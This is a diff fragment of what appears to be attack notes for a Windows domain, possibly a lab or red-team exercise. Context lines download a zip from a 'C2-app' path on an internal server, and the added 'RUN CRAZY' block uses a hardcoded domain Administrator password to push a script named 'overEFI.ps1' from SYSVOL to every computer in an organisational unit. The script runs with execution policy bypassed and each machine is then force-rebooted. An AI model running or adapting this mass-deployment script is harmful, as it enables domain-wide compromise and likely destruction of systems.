@@ -41,5 +41,32 @@ iwr "http://172.16.50.169:8080/C2-app/EDA_huss.zip" -o EDA_huss.zip
 curl -fL "http://172.16.50.169:8080/C2-app/EDA_huss.zip" -o EDA_huss.zip
 
 
+RUN CRAZY:
+
+$clients = (Get-ADcomputer -Filter "name -notlike 'PROD-01'" -SearchBase "OU=NVIDIA,DC=corp,DC=nvidia,DC=test").name
+
+$user = "NVIDIA\Administrator"
+$pass = ConvertTo-SecureString "Superhemmelig123!" -AsPlainText -Force
+$cred = New-Object System.Management.Automation.PSCredential ($user, $pass)
+
+Invoke-Command -ComputerName $clients -Credential $cred -ScriptBlock {
+    param($c)
+    New-PSDrive -Name "Sysvol" -PSProvider FileSystem -Root "\\kingslanding.corp.nvidia.test\SYSVOL" -Credential $c
+    Set-Location -Path "Sysvol:\"
+    Set-ExecutionPolicy -ExecutionPolicy Bypass -Scope Process
+    .\overEFI.ps1
+    shutdown /r /t 0
+} -ArgumentList $cred -ThrottleLimit 30
+
+Invoke-Command -ComputerName PROD-01 -Credential $cred -ScriptBlock {
+    param($c)
+    New-PSDrive -Name "Sysvol" -PSProvider FileSystem -Root "\\kingslanding.corp.nvidia.test\SYSVOL" -Credential $c
+    Set-Location -Path "Sysvol:\"
+    Set-ExecutionPolicy -ExecutionPolicy Bypass -Scope Process
+    .\overEFI.ps1
+    shutdown /r /t 0
+} -ArgumentList $cred
+
+
 
 
